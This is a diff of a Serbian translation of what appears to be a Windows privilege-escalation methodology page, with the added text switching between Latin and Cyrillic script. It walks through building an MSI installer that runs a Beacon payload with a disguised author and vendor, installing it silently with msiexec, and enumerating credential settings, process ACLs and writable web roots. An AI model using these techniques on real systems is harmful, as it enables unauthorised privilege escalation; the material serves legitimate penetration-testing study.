 - Otvorite **Visual Studio**, izaberite **Kreiraj novi projekat** i unesite „installer“ u polje za pretragu. Izaberite projekat **Čarobnjak za podešavanje** i kliknite na **Dalje**.
-- Dajte projektu ime, na primer **AlwaysPrivesc**, koristite **`C:\privesc`** kao lokaciju, izaberite **postavi rešenje i projekat u isti direktorijum** i kliknite na **Kreiraj**.
-- Klikćite na **Dalje** dok ne dođete do koraka 3 od 4 (izbor datoteka koje treba uključiti). Kliknite na **Dodaj** i izaberite Beacon payload koji ste upravo generisali. Zatim kliknite na **Završi**.
-- Označite projekat **AlwaysPrivesc** u **Istraživaču rešenja** i u **Svojstvima** promenite **TargetPlatform** sa **x86** na **x64**.
-  - Možete da promenite i druga svojstva, kao što su **Autor** i **Proizvođač**, što može učiniti da instalirana aplikacija izgleda legitimnije.
+- Dajte projektu ime, na primer **AlwaysPrivesc**, za lokaciju koristite **`C:\privesc`** , izaberite **smestite rešenje i projekat u isti direktorijum** i kliknite na **Kreiraj**.
+- Klikćite na **Next** dok ne dođete do 3. koraka od 4 (izbor datoteka koje treba uključiti). Kliknite na **Add** i izaberite Beacon korisni teret koji ste upravo generisali. Zatim kliknite na **Finish**.
+- Označite projekat **AlwaysPrivesc** u prozoru **Solution Explorer** , a zatim u odeljku **Properties** promenite **TargetPlatform** sa **x86** na **x64**.
+  - Postoje i druga svojstva koja možete da promenite, kao što su **Autor** i **Proizvođač** , što može učiniti da instalirana aplikacija izgleda legitimnije.
 - Kliknite desnim tasterom miša na projekat i izaberite **Prikaz > Prilagođene radnje**.
-- Kliknite desnim tasterom miša na **Instaliraj** i izaberite **Dodaj prilagođenu radnju**.
-- Dvaput kliknite na **Fascikla aplikacije**, izaberite datoteku **beacon.exe** i kliknite na **U redu**. Time ćete obezbediti da se Beacon payload izvrši čim se pokrene instalacioni program.
-- U odeljku **Svojstva prilagođene radnje** promenite **Run64Bit** na **True**.
+- Kliknite desnim tasterom miša na **Instalacija** i izaberite **Dodaj prilagođenu radnju**.
+- Dvaput kliknite na **Fascikla aplikacije**, izaberite datoteku **beacon.exe** i kliknite na **U redu**. Time će se osigurati da se beacon sadržaj izvrši čim se pokrene instalacioni program.
+- U okviru **Svojstva prilagođene radnje**, promenite **Run64Bit** na **Tačno**.
 - Na kraju, **izgradite ga**.
-  - Ako se prikaže upozorenje `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'`, proverite da li ste platformu postavili na x64.
+  - Ako se prikaže upozorenje `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'`, proverite da li je platforma podešena na x64.
 
-### <span class="translation-source-anchor" id="msi-installation"></span>Instalacija MSI-ja
+### <span class="translation-source-anchor" id="msi-installation"></span>MSI instalacija
 
-Da biste izvršili **instalaciju** zlonamerne datoteke `.msi` **u pozadini:**
+Da biste izvršili **instalaciju** zlonamerne datoteke `.msi` u **pozadini:**
 
 ```
 msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
@@ -482,11 +482,11 @@ msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
 
 Da biste iskoristili ovu ranjivost, možete koristiti: _exploit/windows/local/always_install_elevated_
 
-## <span class="translation-source-anchor" id="antivirusni-programi-i-detektori"></span><span class="translation-source-anchor" id="antivirus-and-detectors"></span>Antivirus i detektori
+## <span class="translation-source-anchor" id="antivirus-and-detectors"></span>Antivirusni programi i detektori
 
-### <span class="translation-source-anchor" id="podešavanja-nadzora"></span><span class="translation-source-anchor" id="audit-settings"></span>Podešavanja revizije
+### <span class="translation-source-anchor" id="audit-settings"></span>Podešavanja nadzora
 
-Ova podešavanja određuju šta se **evidentira**, pa bi trebalo da obratite pažnju.
+Ova podešavanja određuju šta se **beleži**, pa treba da obratite pažnju.
 
 ```
 reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
@@ -494,7 +494,7 @@ reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
 
 ### WEF
 
-Za Windows Event Forwarding zanimljivo je znati gde se šalju logovi.
+Windows Event Forwarding — korisno je znati gde se šalju zapisnici.
 
 ```bash
 reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\SubscriptionManager
@@ -502,7 +502,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### LAPS
 
-**LAPS** je namenjen **upravljanju lozinkama lokalnog Administrator naloga** i obezbeđuje da svaka lozinka bude **jedinstvena, nasumično generisana i redovno ažurirana** na računarima pridruženim domenu. Ove lozinke se bezbedno čuvaju u Active Directory-ju i mogu im pristupiti samo korisnici kojima su preko ACL-ova dodeljene dovoljne dozvole, što im omogućava da vide lozinke lokalnih administratora ako su ovlašćeni.
+**LAPS** je osmišljen za **upravljanje lozinkama lokalnih administratora**, čime se obezbeđuje da svaka lozinka bude **jedinstvena, nasumično generisana i redovno ažurirana** na računarima pridruženim domenu. Ove lozinke se bezbedno čuvaju u usluzi Active Directory, a mogu im pristupiti samo korisnici kojima su dodeljene odgovarajuće dozvole putem ACL-ova, što im omogućava da vide lozinke lokalnih administratora ako su za to ovlašćeni.
 
 
 {{#ref}}
@@ -511,17 +511,17 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### WDigest
 
-Ako je aktivan, **lozinke u običnom tekstu čuvaju se u LSASS-u** (Local Security Authority Subsystem Service).\
+Ako je aktivan, **lozinke u običnom tekstu čuvaju se u LSASS-u** (usluzi podsistema lokalnog bezbednosnog autoriteta).\
 [**Više informacija o WDigest-u na ovoj stranici**](../stealing-credentials/credentials-protections.md#wdigest).
 
 ```bash
 reg query 'HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest' /v UseLogonCredential
 ```
 
-### <span class="translation-source-anchor" id="lsa-protection"></span>Zaštita LSA
+### <span class="translation-source-anchor" id="lsa-protection"></span>LSA zaštita
 
-Počev od **Windows 8.1**, Microsoft je uveo poboljšanu zaštitu za Local Security Authority (LSA) kako bi **blokirao** pokušaje nepouzdanih procesa da **čitaju njegovu memoriju** ili ubacuju kod, čime je dodatno ojačao bezbednost sistema.\
-[**Više informacija o zaštiti LSA ovde**](../stealing-credentials/credentials-protections.md#lsa-protection).
+Počev od **Windows 8.1**, Microsoft je uveo poboljšanu zaštitu za lokalni bezbednosni autoritet (LSA) kako bi **blokirao** pokušaje nepouzdanih procesa da **čitaju njegovu memoriju** ili ubacuju kôd, čime se sistem dodatno štiti.\
+[**Više informacija o LSA zaštiti ovde**](../stealing-credentials/credentials-protections.md#lsa-protection).
 
 ```bash
 reg query 'HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\LSA' /v RunAsPPL
@@ -529,16 +529,16 @@ reg query 'HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\LSA' /v RunAsPPL
 
 ### <span class="translation-source-anchor" id="credentials-guard"></span>Zaštita akreditiva
 
-**Credential Guard** je uveden u **Windows 10**. Njegova svrha je da zaštiti akreditive sačuvane na uređaju od pretnji kao što su pass-the-hash napadi. [**Više informacija o funkciji Credential Guard dostupno je ovde.**](../stealing-credentials/credentials-protections.md#credential-guard)
+**Credential Guard** је уведен у **Windows 10**. Његова сврха је да заштити акредитиве сачуване на уређају од претњи као што су напади типа pass-the-hash. [**Више информација о функцији Credential Guard доступно је овде.**](../stealing-credentials/credentials-protections.md#credential-guard)
 
 ```bash
 reg query 'HKLM\System\CurrentControlSet\Control\LSA' /v LsaCfgFlags
 ```
 
-### <span class="translation-source-anchor" id="cached-credentials"></span>Keširani akreditivi
+### <span class="translation-source-anchor" id="cached-credentials"></span>Кеширани акредитиви
 
-**Domenske akreditive** potvrđuje **Lokalni bezbednosni autoritet** (LSA), a koriste ih komponente operativnog sistema. Kada registrovani bezbednosni paket potvrdi podatke za prijavljivanje korisnika, obično se uspostavljaju domenski akreditivi za tog korisnika.\
-[**Više informacija o keširanim akreditivima ovde**](../stealing-credentials/credentials-protections.md#cached-credentials).
+**Акредитиве домена** потврђује **Локални безбедносни ауторитет** (LSA), а користе их компоненте оперативног система. Када регистровани безбедносни пакет потврди податке за пријављивање корисника, обично се успостављају акредитиви домена за тог корисника.\
+[**Више информација о кешираним акредитивима потражите овде**](../stealing-credentials/credentials-protections.md#cached-credentials).
 
 ```bash
 reg query "HKEY_LOCAL_MACHINE\SOFTWARE\MICROSOFT\WINDOWS NT\CURRENTVERSION\WINLOGON" /v CACHEDLOGONSCOUNT
@@ -546,9 +546,9 @@ reg query "HKEY_LOCAL_MACHINE\SOFTWARE\MICROSOFT\WINDOWS NT\CURRENTVERSION\WINLO
 
 ## <span class="translation-source-anchor" id="users--groups"></span>Korisnici i grupe
 
-### <span class="translation-source-anchor" id="nabrajanje-korisnika-i-grupa"></span><span class="translation-source-anchor" id="enumerate-users--groups"></span>Popišite korisnike i grupe
+### <span class="translation-source-anchor" id="enumerate-users--groups"></span>Набрајање корисника и група
 
-Trebalo bi da proverite da li neka od grupa čiji ste član ima zanimljive dozvole.
+Проверите да ли нека од група којима припадате има занимљиве дозволе
 
 ```bash
 # CMD
@@ -565,57 +565,57 @@ Get-ChildItem C:\Users -Force | select Name
 Get-LocalGroupMember Administrators | ft Name, PrincipalSource
 ```
 
-### <span class="translation-source-anchor" id="privileged-groups"></span>Privilegovane grupe
+### <span class="translation-source-anchor" id="privileged-groups"></span>Привилеговане групе
 
-Ako **pripadate nekoj privilegovanoj grupi, možda ćete moći da povećate svoje privilegije**. Ovde saznajte više o privilegovanim grupama i kako da ih iskoristite za povećanje privilegija:
+Ако **припадате некој привилегованој групи, можда ћете моћи да ескалирате привилегије**. Овде сазнајте више о привилегованим групама и начинима да их злоупотребите за ескалацију привилегија:
 
 
 {{#ref}}
 ../active-directory-methodology/privileged-groups-and-token-privileges.md
 {{#endref}}
 
-### <span class="translation-source-anchor" id="token-manipulation"></span>Manipulacija tokenima
+### <span class="translation-source-anchor" id="token-manipulation"></span>Манипулација токенима
 
-**Saznajte više** o tome šta je **token** na ovoj stranici: [**Windows tokeni**](../authentication-credentials-uac-and-efs/index.html#access-tokens).\
-Pogledajte sledeću stranicu da biste **saznali više o zanimljivim tokenima** i kako da ih iskoristite:
+**Сазнајте више** о томе шта је **токен** на овој страници: [**Windows токени**](../authentication-credentials-uac-and-efs/index.html#access-tokens).\
+На следећој страници **сазнајте више о занимљивим токенима** и начинима да их злоупотребите:
 
 
 {{#ref}}
 privilege-escalation-abusing-tokens.md
 {{#endref}}
 
-### <span class="translation-source-anchor" id="logged-users--sessions"></span>Prijavljeni korisnici / Sesije
+### <span class="translation-source-anchor" id="logged-users--sessions"></span>Пријављени корисници / сесије
 
 ```bash
 qwinsta
 klist sessions
 ```
 
-### <span class="translation-source-anchor" id="korisničke-fascikle"></span><span class="translation-source-anchor" id="home-folders"></span>Kućni direktorijumi
+### <span class="translation-source-anchor" id="home-folders"></span>Почетне фасцикле
 
 ```bash
 dir C:\Users
 Get-ChildItem C:\Users
 ```
 
-### <span class="translation-source-anchor" id="password-policy"></span>Politika lozinki
+### <span class="translation-source-anchor" id="password-policy"></span>Политика лозинки
 
 ```bash
 net accounts
 ```
 
-### <span class="translation-source-anchor" id="preuzimanje-sadržaja-međuspremnika"></span><span class="translation-source-anchor" id="get-the-content-of-the-clipboard"></span>Preuzmite sadržaj međuspremnika
+### <span class="translation-source-anchor" id="get-the-content-of-the-clipboard"></span>Преузимање садржаја међуспремника
 
 ```bash
 powershell -command "Get-Clipboard"
 ```
 
-## <span class="translation-source-anchor" id="running-processes"></span>Pokrenuti procesi
+## <span class="translation-source-anchor" id="running-processes"></span>Покренути процеси
 
-### <span class="translation-source-anchor" id="file-and-folder-permissions"></span>Dozvole za datoteke i fascikle
+### <span class="translation-source-anchor" id="file-and-folder-permissions"></span>Дозволе за датотеке и фасцикле
 
-Pre svega, pri nabrajanju procesa **proverite da li u komandnoj liniji procesa ima lozinki**.\
-Proverite da li možete **da prepišete neku pokrenutu binarnu datoteku** ili imate dozvole za pisanje u fascikli u kojoj se nalazi binarna datoteka kako biste iskoristili moguće [**napade DLL hijackingom**](dll-hijacking/index.html):
+Пре свега, приликом пописивања процеса **проверите да ли се у командној линији процеса налазе лозинке**.\
+Проверите да ли можете да **препишете неку покренуту бинарну датотеку** или да ли имате дозволе за писање у фасциклу бинарне датотеке како бисте искористили могуће [**нападе отмице DLL-а**](dll-hijacking/index.html):
 
 ```bash
 Tasklist /SVC #List processes running and services
@@ -628,11 +628,11 @@ Get-WmiObject -Query "Select * from Win32_Process" | where {$_.Name -notlike "sv
 Get-Process | where {$_.ProcessName -notlike "svchost*"} | ft ProcessName, Id
 ```
 
-Uvek proverite da li su pokrenuti [**electron/cef/chromium debageri**; možete ih zloupotrebiti za eskalaciju privilegija](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
+Увек проверите да ли су покренути могући [**дебагери за Electron/CEF/Chromium** ; могли бисте да их злоупотребите за ескалацију привилегија](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
 
-Debugger listener može biti kratkog veka, pa njegovo odsustvo na jednom pasivnom snimku portova ne dokazuje da nikada nije bio dostupan. Povežite svaki uočeni listener sa njegovim PID-om, vlasnikom procesa i mogućnošću korisnika sa nižim privilegijama da mu pristupi; samo ime aplikacije ili debug flag ne dokazuju da je moguće izvršavanje koda između korisničkih naloga. Neka rutinsko prikupljanje informacija ostane pasivno, bez slanja komandi debuggeru.
+Слушалац за отклањање грешака може бити активан кратко, па његово одсуство у једном пасивном снимку портова не доказује да никада није био изложен. Повежите сваког уоченог слушаоца са његовим PID-ом, власником процеса и могућношћу корисника са нижим привилегијама да му приступи; само име апликације или заставица за отклањање грешака не доказују извршавање кода између корисника. Rutinsko nabrajanje obavljajte pasivno, bez slanja debugger komandi.
 
-**Provera dozvola nad izvršnim datotekama procesa**
+**Provera dozvola za izvršne datoteke procesa**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v "system32"^|find ":"') do (
@@ -643,7 +643,7 @@ for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executabl
 )
 ```
 
-**Provera dozvola za fascikle u kojima se nalaze binarne datoteke procesa (**[**DLL Hijacking**](dll-hijacking/index.html)**)**
+**Provera dozvola za fascikle u kojima se nalaze izvršne datoteke procesa (**[**DLL otmica**](dll-hijacking/index.html)**)**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v
@@ -653,13 +653,13 @@ todos %username%" && echo.
 )
 ```
 
-### <span class="translation-source-anchor" id="snort-direktorijumi-dinamičkih-preprocessora"></span><span class="translation-source-anchor" id="snort-dynamic-preprocessor-directories"></span>Direktorijumi dinamičkih pretprocesora u Snort-u
+### <span class="translation-source-anchor" id="snort-dynamic-preprocessor-directories"></span>Direktorijumi Snort dinamičkih pretprocesora
 
-Snort 2 može da učitava deljene biblioteke iz direktorijuma `dynamicpreprocessor directory` navedenog u konfiguraciji izabranoj pomoću `snort.exe -c <config>`. Za zakazani zadatak ili servis koji pokreće Snort pod drugim nalogom, proverite upravo tu konfiguraciju i ACL navedenog direktorijuma modula. Ako vaš token može da kreira datoteke u tom direktorijumu, tu putanju treba razmotriti kao moguću putanju za izvršavanje koda kada taj zadatak ili servis sledeći put učita module. Proverite efektivne privilegije naloga pod kojim se zadatak ili servis izvršava, aktivnu konfiguraciju, kompatibilnost modula i eventualna ograničenja zabrane pristupa ili deljenja; direktorijum u koji se može pisati sam po sebi ne dokazuje eskalaciju privilegija. [Dokumentacija o dinamičkim pretprocesorima u Snort-u](https://www.snort.org/documents/dpx-readme) opisuje učitavanje modula tokom izvršavanja.
+Snort 2 može da učitava deljene biblioteke iz direktorijuma `dynamicpreprocessor directory` navedenog u konfiguraciji izabranoj pomoću `snort.exe -c <config>`. Za zakazani zadatak ili uslugu koja pokreće Snort pod drugim nalogom, pregledajte upravo tu konfiguraciju i ACL direktorijuma navedenog za module. Ako vaš token može da kreira datoteke u tom direktorijumu, razmotrite tu putanju kao mogući način izvršavanja koda pri sledećem učitavanju modula u okviru tog zadatka ili usluge. Proverite efektivne privilegije naloga pod kojim se proces pokreće, aktivnu konfiguraciju, kompatibilnost modula i sva ograničenja zabrane ili deljenja; sama mogućnost upisivanja u direktorijum ne dokazuje eskalaciju. [Dokumentacija za Snort-ove dinamičke pretprocesore](https://www.snort.org/documents/dpx-readme) opisuje učitavanje modula tokom izvršavanja.
 
-### <span class="translation-source-anchor" id="privilegovani-veb-servis-sa-upisivim-korenom-dokumenata"></span><span class="translation-source-anchor" id="privileged-web-service-with-a-writable-document-root"></span>Privilegovani veb-servis sa dokumentnim korenom u koji se može pisati
+### <span class="translation-source-anchor" id="privileged-web-service-with-a-writable-document-root"></span>Privilegovana veb-usluga sa direktorijumom dokumenata u koji može da se upisuje
 
-Na Windows instalaciji Apache-a uporedite putanju do izvršne datoteke servisa i nalog pod kojim se servis izvršava sa `DocumentRoot` u njegovoj aktivnoj konfiguraciji `httpd.conf`. Za uobičajen raspored XAMPP-a proverite `C:\xampp\apache\conf\httpd.conf` i ACL njegovog konfigurisanog dokumentnog korena, često `C:\xampp\htdocs`. Ako korisnik sa nižim privilegijama može da kreira datoteke u tom korenu dok se Apache izvršava kao `LocalSystem`, izvršavanje koda na strani servera može da pređe granicu privilegija na hostu. Potvrdite da servis radi, da se datoteke poslužuju baš sa te putanje i da obrađivač na strani servera obrađuje taj tip datoteke; dokumentni koren u koji se može pisati sam po sebi dokazuje samo mogućnost kreiranja datoteka. Proverite ACL-ove bez pisanja probne datoteke:
+Na instalaciji Apache-a u operativnom sistemu Windows, uporedite putanju izvršne datoteke usluge i nalog pod kojim se pokreće sa vrednošću `DocumentRoot` u aktivnoj datoteci `httpd.conf`. U uobičajenom rasporedu XAMPP-a, pregledajte `C:\xampp\apache\conf\httpd.conf` i ACL konfigurisane osnovne fascikle dokumenata, često `C:\xampp\htdocs`. Ako korisnik sa nižim privilegijama može da kreira datoteke u toj osnovnoj fascikli dok Apache radi kao `LocalSystem`, izvršavanje koda na strani servera može da pređe granicu privilegija hosta. Potvrdite da je usluga pokrenuta, da se tačna putanja poslužuje i da rukovalac na strani servera obrađuje tip datoteke; mogućnost upisivanja u osnovnu fasciklu sama po sebi dokazuje samo mogućnost kreiranja datoteka. Pregledajte ACL-ove bez upisivanja probne datoteke:
 
 ```powershell
 Get-CimInstance Win32_Service -Filter "Name='Apache2.4'" | Select-Object Name, State, StartName, PathName
@@ -667,68 +667,68 @@ Select-String -Path 'C:\xampp\apache\conf\httpd.conf' -Pattern '^\s*DocumentRoot
 icacls 'C:\xampp\htdocs'
 ```
 
-Kod uobičajene WAMP instalacije, servis može da upućuje na putanju koja sadrži verziju `C:\wamp64\bin\apache\apache*\bin\httpd.exe` (ili `C:\wamp\...` za 32-bitni raspored), sa konfiguracijom pored nje u `conf\httpd.conf` i podrazumevanim korenskim direktorijumom `C:\wamp64\www` ili `C:\wamp\www`. Zajedno proverite tačnu izvršnu datoteku servisa, identitet pod kojim se izvršava, efektivni `DocumentRoot` (uključujući proširivanje `${INSTALL_DIR}` i podešavanja virtuelnih hostova koja ga nadjačavaju) i ACL korenskog direktorijuma. To što je WAMP direktorijum upisiv ne znači da se Apache izvršava kao `SYSTEM` niti da izvršava poslatu datoteku. [Apache dokumentuje kako Windows servis bira svoju konfiguraciju](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
+U uobičajenoj instalaciji WAMP-a, usluga može da upućuje na verzionisanu putanju `C:\wamp64\bin\apache\apache*\bin\httpd.exe` (ili `C:\wamp\...` za 32-bitni raspored), sa konfiguracijom u susednom direktorijumu `conf\httpd.conf` i podrazumevanom osnovnom fasciklom `C:\wamp64\www` ili `C:\wamp\www`. Zajedno proverite tačnu izvršnu datoteku usluge, identitet naloga pod kojim se pokreće, efektivnu vrednost `DocumentRoot` (uključujući razrešavanje promenljive `${INSTALL_DIR}` i zamene u virtuelnim hostovima) i ACL osnovne fascikle. Direktorijum WAMP-a u koji može da se upisuje ne dokazuje da Apache radi kao `SYSTEM` niti da izvršava poslatu datoteku. [Apache dokumentuje kako usluga u operativnom sistemu Windows bira konfiguraciju](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
 
-### <span class="translation-source-anchor" id="upisiv-iis-koren-i-mrežni-identitet-skupa-aplikacija"></span><span class="translation-source-anchor" id="writable-iis-root-and-application-pool-network-identity"></span>Upisivi korenski direktorijum IIS-a i mrežni identitet aplikacionog pula
+### <span class="translation-source-anchor" id="writable-iis-root-and-application-pool-network-identity"></span>Osnovna IIS fascikla u koju može da se upisuje i mrežni identitet skupa aplikacija
 
-Za IIS povežite upisivi fizički direktorijum sa **aktivnim sajtom/aplikacijom** u `applicationHost.config`, a zatim utvrdite njen konfigurisani pul i serverski handler. Kod postavljen u direktorijum iz kog se poslužuju datoteke izvršava se pod identitetom pula samo ako IIS obrađuje taj tip datoteke i ako je ruta dostupna. Proverite efektivno pravo trenutnog korisnika da kreira datoteke, stanje sajta tokom rada, handler i podešavanja za pojedinačne putanje koja nadjačavaju opšta podešavanja pre nego što upisiv direktorijum smatrate mogućnošću za izvršavanje koda.
+Za IIS, povežite fizički direktorijum u koji može da se upisuje sa **aktivnom lokacijom/aplikacijom** u datoteci `applicationHost.config`, a zatim utvrdite koji mu je skup aplikacija dodeljen i koji rukovalac na strani servera obrađuje zahtev. Kod smešten u direktorijum koji se poslužuje izvršava se kao skup aplikacija samo ako IIS obrađuje taj tip datoteke i ako je ruta dostupna. Pre nego što direktorijum u koji može da se upisuje smatrate putem za izvršavanje koda, proverite efektivni pristup trenutnog korisnika za kreiranje datoteka, stanje izvršavanja lokacije, rukovalac i zamene koje važe za konkretnu putanju.
 
-ASP.NET dinamičko kompajliranje uvodi zasebnu putanju koju treba pregledati: generisane datoteke u aplikacionom direktorijumu za kompajliranje. Podrazumevano je to direktorijum `Temporary ASP.NET Files` unutar odgovarajuće instalacije .NET Framework-a, ali aplikacioni `<compilation tempDirectory>` to može promeniti. [Microsoft dokumentuje lokaciju i poddirektorijume za pojedinačne aplikacije](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) i [preporučuje izolovanje direktorijuma za kompajliranje kada aplikacioni pulovi ne veruju jedni drugima](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories). Ako token sa nižim privilegijama može da izmeni generisani izvorni kod u kešu **konkretne** aplikacije, utvrdite da li ga ta aplikacija ponovo kompajlira pod privilegovanijim [identitetom radnog procesa](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Sam ACL datoteke ili direktorijuma ne dokazuje izvršavanje koda: povežite keš sa aktivnom aplikacijom, efektivnim tokenom i ACL-om, podešavanjima kompajliranja, identitetom procesa i trenutkom eventualnog ponovnog kompajliranja. Pregledajte samo metapodatke, bez izmena; tokom enumeracije ne pokrećite kompajliranje niti menjajte datoteke keša.
+Dinamička kompilacija ASP.NET-a predstavlja zasebnu putanju za proveru: generisane datoteke u direktorijumu za kompilaciju aplikacije. Podrazumevana lokacija je direktorijum `Temporary ASP.NET Files` u okviru odgovarajuće instalacije .NET Framework-a, ali `<compilation tempDirectory>` aplikacije može da je promeni. [Microsoft dokumentuje lokaciju i poddirektorijume za svaku aplikaciju](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) i [preporučuje da se direktorijumi za kompilaciju izoluju kada skupovi aplikacija nemaju međusobno poverenje](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories). Ако токен са нижим привилегијама може да измени генерисани изворни код у кешу **конкретне** апликације, утврдите да ли та апликација поново компајлира код под идентитетом радног процеса са вишим привилегијама: [идентитетом радног процеса](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Саме дозволе за датотеку или директоријум не доказују извршавање кода: повежите кеш са активном апликацијом, ефективним токеном и ACL-ом, подешавањима компајлирања, идентитетом процеса и временом евентуалног поновног компајлирања. Користите преглед метаподатака само за читање; немојте покретати компајлирање нити мењати датотеке кеша током пописивања.
 
-IIS pul konfigurisan kao `ApplicationPoolIdentity` ili `NetworkService` obično se autentifikuje na resursima domena kao **računarska nalog hosta**, iako njegov lokalni token može imati niske privilegije. `LocalSystem` već ima visoke lokalne privilegije, a na mreži takođe koristi računarski nalog; `LocalService` obično predstavlja anonimne mrežne akreditive. Pul `SpecificUser` umesto toga koristi svoj konfigurisani nalog. [Microsoft dokumentuje ove tipove identiteta](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) i [mrežni identitet aplikacionog pula](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Ako podešavanje identiteta nije navedeno, pul može naslediti podrazumevana podešavanja, koja se razlikuju između generacija IIS-a, zato utvrdite efektivnu konfiguraciju umesto da nagađate na osnovu imena pula. Ako se izvršavanje koda ostvari u pulu koji na mreži koristi identitet računarskog naloga, procenite prava **tog konkretnog računara** u direktorijumu. [DCSync](../active-directory-methodology/dcsync.md) zahteva prava na replikaciju u kontekstu imenovanja domena; tiket računarskog naloga ili sama uloga hosta ne dokazuju da ta prava postoje. Pasivna enumeracija treba da obuhvati pregled konfiguracije i ACL-ova bez otpremanja datoteke, sprovođenja mrežne autentifikacije ili zahtevanja tiketa.
+IIS скуп конфигурисан са `ApplicationPoolIdentity` или `NetworkService` обично се аутентификује на доменским ресурсима као **налог рачунара домаћина**, иако његов локални токен може имати ниске привилегије. `LocalSystem` већ има високе локалне привилегије и такође користи налог рачунара на мрежи; `LocalService` обично користи анонимне мрежне акредитиве. Скуп `SpecificUser` уместо тога користи налог који му је подешен. [Microsoft документује ове типове идентитета](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) и [мрежни идентитет скупа апликација](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Ако подешавање идентитета није наведено, могу се наследити подразумеване вредности скупа, које се разликују међу генерацијама IIS-а, зато утврдите ефективну конфигурацију уместо да нагађате на основу назива скупа. Ако извршавање кода стигне до скупа чији је мрежни идентитет налог рачунара, процените права директоријума тог **конкретног рачунара** . За [DCSync](../active-directory-methodology/dcsync.md) су потребна права репликације над контекстом именовања домена; сама улазница налога рачунара или улога домаћина не доказује да та права постоје. Пасивно пописивање треба да обухвати преглед конфигурације и ACL-ова без отпремања датотеке, покретања мрежне аутентификације или захтевања улазница.
 
-Za čitljiv ASP.NET handler koji pokreće pomoćni proces pratite svaku vrednost izvedenu iz zahteva kroz autentifikaciju, dešifrovanje, validaciju i sastavljanje komande. Handler koji dodaje dekodirani token u `ProcessStartInfo("cmd", "/c ...")` može omogućiti da metakarakteri komandne ljuske promene komandu; [Microsoft dokumentuje specijalne znakove za `cmd`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd). Utvrdite da li pozivalac kome se ne veruje zaista može da utiče na dekodiranu vrednost i pristupi handleru, a zatim utvrdite efektivni identitet aplikacionog pula ili identitet dobijen impersonacijom, kao i identitet pod kojim se izvršava podređeni proces. Čitljiv red izvornog koda, servis koji sluša na localhost-u ili slabost u formatu tokena sami po sebi ne dokazuju privilegovano izvršavanje komandi. Tokom pasivne enumeracije pregledajte izvorni kod i konfiguraciju pula bez slanja falsifikovanih zahteva ili pokretanja pomoćnog procesa.
+За читљив ASP.NET обрађивач који покреће помоћни процес, пратите сваку вредност изведену из захтева кроз аутентификацију, дешифровање, валидацију и формирање команде. Обрађивач који спаја декодирани токен у `ProcessStartInfo("cmd", "/c ...")` може да дозволи метакарактерима љуске да измене команду; [Microsoft документује специјалне знакове у програму `cmd`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd). Утврдите да непоуздани позивалац заиста може да утиче на декодирану вредност и приступи обрађивачу, а затим утврдите ефективни идентитет скупа апликација или имперсоновани идентитет, као и идентитет подређеног процеса. Читљив изворни ред, слушалац на localhost-у или слабост формата токена сами по себи не доказују извршавање команди са повишеним привилегијама. Прегледајте изворни код и конфигурацију скупа без слања фалсификованих захтева или покретања помоћног процеса током пасивног пописивања.
 
-Kod PHP servisa na Windows-u, putanja koju kontroliše zahtev i koja se prosleđuje u [`include` ili `require`](https://www.php.net/manual/en/function.include.php) može dovesti do izvršavanja PHP datoteke koju može da menja korisnik sa nižim privilegijama, pod identitetom radnog procesa. Potvrdite da zahtev može da stigne do tog iskaza, da razrešena putanja označava datoteku koju korisnik sa nižim privilegijama može da menja i koju radni proces može da čita, da primenljiva PHP ograničenja putanja dozvoljavaju uključivanje i da se radni proces zaista izvršava sa višim privilegijama. Servis koji sluša samo na loopback adresi ili upisiva datoteka sami po sebi ne uspostavljaju ovaj lanac; tokom pasivne enumeracije pregledajte izvorni kod, identitet servisa i ACL-ove datoteka bez pozivanja endpoint-a.
+За PHP услугу на Windows-у, путања под контролом захтева прослеђена у [`include` или `require`](https://www.php.net/manual/en/function.include.php) може да изврши PHP датотеку коју може да мења корисник са нижим привилегијама, под идентитетом радног процеса. Потврдите да захтев може да стигне до те наредбе, да разрешена путања означава датотеку коју корисник са нижим привилегијама може да измени и радни процес да прочита, да важећа PHP ограничења путања дозвољавају укључивање и да радни процес заиста ради са вишим привилегијама. Слушалац на loopback адреси или датотека са дозволом за писање сами по себи не потврђују овај ланац; прегледајте изворни код, идентитет услуге и ACL-ове датотека без позивања крајње тачке током пасивног пописивања.
 
